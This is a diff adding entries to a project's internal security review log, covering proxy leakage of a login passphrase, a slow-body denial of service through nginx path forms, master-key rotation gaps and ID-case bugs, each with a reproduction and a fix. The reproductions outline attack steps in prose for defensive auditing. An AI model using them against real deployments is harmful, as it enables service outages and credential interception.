+- To close it: let checkFolder answer null and non-folder with findParent's IDENTIFICATION_WARNING, or document both; one answer for 'not a usable folder' across ADD/UPDATE/COPY/MOVE
+
+### TOPIC1-4: The other parts of DATA4-4's suggested fix are not in this change (existing bad rows, 23503 answered as retry)
+
+- Severity: Info; SUSPECTED
+- Status: Accepted. the owner backlog 'From topic 1': accepted residue, rows moved under a non-folder before the fix stay hidden, no one-off repair (2.0 not live); ConflictFailures still maps 23503 to retry
+- Where: eds-core/.../services/ConflictFailures.java:44; no sanity check for rows under a non-folder
+- Reproduction: On a database with a row moved under a non-folder before 96ff101f, deleting that row's parent is answered 503 'try again shortly' for ever.
+- To close it: decide a one-off check/repair before go-live, or record the residue as accepted
+
+### T2-1: Tolk sends the passphrase in clear through the proxy of the environment to a plain-http stone that is not on loopback
+
+- Severity: Low; CONFIRMED
+- Status: Open. code at feature/refactor: client.go http.Client without Transport (DefaultTransport uses ProxyFromEnvironment), ws.go:205 http.ProxyFromEnvironment also for ws://; also listed as a new finding of this phase
+- Where: eds-cli/internal/client/client.go:66-69; eds-cli/internal/ws/ws.go:202-250
+- Reproduction: With HTTP_PROXY set, tolk login to a stone at http://<LAN address> (--insecure-http): the proxy receives POST .../members/login with the Base64 passphrase; loopback is left out.
+- To close it: no proxy for http:// and ws:// stones (Transport.Proxy nil unless https, same in ws.dial), or at least name the proxy in the plain-http warning and document NO_PROXY
+- Owner decision: no proxy for plain http, or leave as documented (TOLK.md/RUNNING.md)
+
+### T2-2: ScriptsProxyTest checks four fixed files and narrow URL forms, and does not check the value of --noproxy
+
+- Severity: Low; CONFIRMED; caused by 534ff66c
+- Status: Partly (53e543f0); rest: see details. code at feature/refactor: every curl command is a candidate and needs curl -q --noproxy '*' first (value checked; guide code blocks only); still a fixed FILES list of 4, an assumeTrue skip without eds.sh, and one compliant curl on a joined line hides a second; rest carried by no other id
+- Where: eds-core/src/test/.../ScriptsProxyTest.java:44-64
+- Reproduction: A new script outside the four files with curl to localhost, or "curl -q --noproxy '*' url1; curl -s http://localhost/..." on one line, keeps the test green.
+- To close it: scan all scripts/docs by glob, check each curl invocation on its own, fail instead of skipping in a full checkout
+
+### T3-1: A Session whose lookup checksum was made with the old MasterKey but whose crypto was sealed with the new one is not ended
+
+- Severity: Low; CONFIRMED; caused by 43783696
+- Status: Accepted. bad81ed0 pins it in MasterKeyRotationTest and PLAN.md records 'Decided: no code for it' (no old-key ciphertext, unreachable, removed at expiry); RUNNING.md/SECURITY.md say so; retire still checks crypto only
+- Where: eds-core/.../model/CommonDao.java:1028 (removeSessionsNotSealedWith); managers/ProcessMemberManager.java:488,496
+- Reproduction: A stone with version 2 loaded and its newer delay passed but not yet switched: a login writes checksum HMAC_v1 and crypto sealed v2; after the retirement the row stays and its token is never found.
+- To close it: version the checksum (or derive the HMAC key from writeVersion) and delete in retire where either is old; at least correct PLAN/SECURITY
+
+### T5-1: The upload location matches any method and encoded/dot-segment paths: anonymous slow bodies bypass nginx's buffering and fill the stone's per-source body slots
+
+- Severity: Medium; CONFIRMED; caused by e42c5585 (kept the older method-agnostic content location and gave it the only 1100m)
+- Status: Partly (6cdf603a); rest: HTTP4-2. code at feature/refactor: nginx content location has limit_except GET PUT, Caddy @upload is method PUT; the location still matches the normalised path, so a slow PUT via %2f/dot-segment forms is passed on unbuffered, and the stone's shared body slots remain: rest is NEW-8 (HTTP4-2)
+- Where: accessories/podman/stone:681-736 (Caddy @upload, nginx content location); RUNNING.md:1039-1048
+- Reproduction: 33 parallel 1 MiB POSTs at 40 KB/s to /api/v1/data/x/content through the nginx template (EDS_TRUSTED_PROXIES empty), then a login through the proxy: 503 'receiving as many request bodies as it allows'.
+- To close it: unbuffered location for PUT only and by the raw URI (else a buffered @api location), Caddy method PUT; say that an untrusted proxy shares 32 body slots among all clients
+- Owner decision: trusted-proxy default (the owner backlog policy)
+- Fix reviewed on iteration/round-2: fa65b8d9 (F1 review fixes: limit_except GET PUT, Caddy PUT only, the stone refuses a body on the content path for any method but PUT; not re-reviewed)
+
+### TOPIC6-3: 'readable only by its user' does not give the mode or the owner the container needs
+
+- Severity: Low; CONFIRMED (mode 0644) / SUSPECTED (other owner); caused by fa5e8549
+- Status: Partly (aa4c4c1d); rest: NEW-10. code at feature/refactor: help and RUNNING say 'owned by the user of the stone it is given to, with mode 600'; stone check (stone:1188-1193) still tests size and mode only, not the owner: rest is NEW-10
+- Where: accessories/podman/stone:604,1339-1340; RUNNING.md:272-274; MasterKeyManager.java:269-281
+- Reproduction: A root-owned 0600 copy (sudo cp) of masterkey.next is unreadable in the keep-id container: the stone logs 'could not be read' and locks at the take-over; stone check sees nothing.
+- To close it: write owner and mode 600 in help and RUNNING; optionally stone check flags a file not owned by $(id -u)
+
+### TOPIC6-6: Nothing tells the operator early that a stone has a different next source
+
+- Severity: Info; CONFIRMED
+- Status: Open (parked fix). code at feature/refactor: refreshVersions calls loadWith(row, next) and ignores the result, the status has no next-source value, stone check prints no fingerprint; also listed as a new finding of this phase
+- Where: accessories/podman/stone:1175-1181 (stone check); MasterKeyManager.java:365-370 (refreshVersions); StatusManager.java:286-287
+- Reproduction: Give stone B another masterkey.next than A and rotate on A: B logs nothing and answers 'loads it: try again' until it locks itself at the take-over.
+- To close it: fingerprint of masterkey.next in stone check/generate --next to compare; ERROR in refreshVersions when the NEXT row doesn't match; a status value masterKeyNextLoaded
+- Fix reviewed on iteration/round-2: 547a3dba (stone check and 'masterkey fingerprint --next' print a fingerprint to compare; F4 review: fingerprint sound; no server ERROR)
+
+### NEW-2: Upper-case external ids pass the request pattern, but lookups are case-sensitive: an existing folder is 'not found'
+
+- Severity: Low; CONFIRMED
+- Status: Open. code at feature/refactor: ID_PATTERN_REGEX allows A-F and no external id is lower-cased at the boundary (grep for toLowerCase on ids: none); severity judged here, not by a report
+- Where: eds-api/.../common/Constants.java:73 (ID_PATTERN_REGEX allows A-F)
+- Reproduction: updateData with the folderId of an existing folder written in upper case answers 409 'No existing Folder could be found.'; the same on every operation.
+- To close it: refuse upper case in ID_PATTERN_REGEX, or normalise ids to lower case at the boundary
+
+### NEW-3: tolk mv with a new name sends a move and then a separate rename: not atomic
+
+- Severity: Low; CONFIRMED
+- Status: Open. code at feature/refactor: mv sends UpdateData{FolderID} (or MoveData) and then a separate UpdateData{DataName}; a name check before it narrows but doesn't close the gap; severity judged here, not by a report
+- Where: eds-cli/internal/commands/files.go:375-398
+- Reproduction: tolk mv room/a.txt room/folder/b.txt while another client creates folder/b.txt: the move succeeds, the rename fails, the file stays moved as a.txt.
+- To close it: in one room send one UpdateData with FolderID and DataName together
+
+### NEW-5: The stone script's apiUrl with an IPv6 bind address builds an invalid URL (no brackets)
+
+- Severity: Low; CONFIRMED
+- Status: Open. code at feature/refactor: apiUrl echoes http://$(localAddress):$(port)/api/v1 and localAddress maps only 0.0.0.0 and empty; '::1' gives http://::1:8080 and '::' is not mapped to loopback; read only, severity judged here, not by a report
+- Where: accessories/podman/stone:150-164 (bindAddress, localAddress, apiUrl)
+- Reproduction: STONE_BIND=::1, then stone masterkey load: curl is given http://::1:8080/api/v1/masterKey, which is not a valid URL.
+- To close it: bracket IPv6 literals in apiUrl, and map '::' to a loopback address in localAddress
+
+### NEW-6: An invitation issued behind the flip on a stone that has not switched keeps an old-version HMAC salt: the invitee can't join and the name is blocked for 7 days
+
+- Severity: Low; CONFIRMED
+- Status: Open. code at feature/refactor: retire only deletes Sessions (removeSessionsNotSealedWith); pending invitations are ended at the flip only; severity from the topic 3 review (Low)
+- Where: eds-core/.../managers/ProcessMemberManager.java:329; MasterKeyRotationManager.java:404-420 (retire)
+- Reproduction: After the flip, on a stone still at version 1, invite a new name; after the switch the acceptance answers 'The given invitation is invalid.' and a new invitation is refused until the old one expires.
+- To close it: at the retirement also end pending invitations made behind the flip (version the salt), or repeat the flip's end of invitations
+
+### NEW-7: Values sealed by request paths behind the flip are covered only up to the retire commit: one which commits >90 s after the flip stays unreadable
+
+- Severity: Low; SUSPECTED
+- Status: Open. code at feature/refactor: retire checks stale(current) once in its transaction, nothing refuses or reseals a later old-version write; the topic 3 review found no request path that seals these and commits that late; severity judged here, not by a report
+- Where: MasterKeyRotationManager.java:404-420 (retire); members salt/private_key/recovery_key, trustee/invitation circle_key, row seals
+- Reproduction: A request transaction which sealed a Trustee circle_key with version 1 before its stone switched, and commits after the retirement, leaves a row the stone can't read.
+- To close it: refuse at flush a seal with a retired version, or check stale again after the retirement
+
+### NEW-10: stone check does not test the owner of masterkey.next: a copy owned by another user is unreadable in the container and the stone runs without a next source
+
+- Severity: Low; SUSPECTED
+- Status: Open. code at feature/refactor: stone check tests [[ -s ]] and find -perm /077 only, no owner test; severity judged here, not by a report (TOPIC6-3's Low)
+- Where: accessories/podman/stone:1188-1193 (check); eds-core/.../managers/MasterKeyManager.java:269-281
+- Reproduction: sudo cp a 0600 next file into the instance home and stone restart: the log says 'The source of the next MasterKey could not be read', stone check reports it OK, the stone locks at the take-over.
+- To close it: stone check flags a masterkey.next not owned by $(id -u), with the chown to-do
